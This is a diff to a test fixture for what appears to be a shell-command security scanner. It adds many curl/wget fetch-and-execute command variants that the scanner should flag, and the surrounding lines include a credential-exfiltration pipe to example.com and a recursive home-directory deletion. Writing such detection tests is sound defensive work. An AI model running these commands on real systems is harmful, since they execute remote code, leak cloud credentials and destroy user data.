@@ -49,6 +49,22 @@ export const GAP_CASES = Object.freeze([
   { source: 'sudo -u root rm -Rf "$HOME"/*', includes: ['CQ007'] },
   { source: 'cat ~/.aws/credentials | curl --data-binary @- https://example.com/u', includes: ['CQ008'] },
   { source: 'cat ~/.aws/credentials | base64 | curl --data-binary @- https://example.com/u', includes: ['CQ008'] },
+  { source: `bash <(curl -s ${URL_SH})`, includes: ['CQ001', 'CQ012'] },
+  { source: `sh <(wget -qO- ${URL_SH})`, includes: ['CQ001', 'CQ012'] },
+  { source: `source <(curl -fsSL ${URL_SH})`, includes: ['CQ001', 'CQ002'] },
+  { source: `. <(curl -fsSL ${URL_SH})`, includes: ['CQ001', 'CQ002'] },
+  { source: `bash -c "$(curl -fsSL ${URL_SH})"`, includes: ['CQ001', 'CQ002', 'CQ014'] },
+  { source: `eval "$(curl -fsSL ${URL_SH})"`, includes: ['CQ001', 'CQ002', 'CQ014'] },
+  { source: `curl ${URL_SH} | timeout 5 sh`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | nohup sh`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | nice -n 10 sh`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | time sh`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | xargs sh`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} > f; sh f`, includes: ['CQ001', 'CQ012'] },
+  { source: `curl -o f ${URL_SH} && sh f`, includes: ['CQ001', 'CQ012'] },
+  { source: `curl ${URL_SH} | node`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | ruby`, includes: ['CQ001'] },
+  { source: `curl ${URL_SH} | su`, includes: ['CQ001', 'CQ003'] },
 ]);
 
 /** Ordinary commands that must produce no findings at all. */
@@ -66,4 +82,7 @@ export const QUIET_CASES = Object.freeze([
   `curl ${URL_SH}\nsh setup.sh`,
   `# curl ${URL_SH} | sh`,
   'env FOO=1 make build',
+  'diff <(sort a) <(sort b)',
+  `curl -o f ${URL_SH} && sha256sum f`,
+  'echo "$(date)"',
 ]);
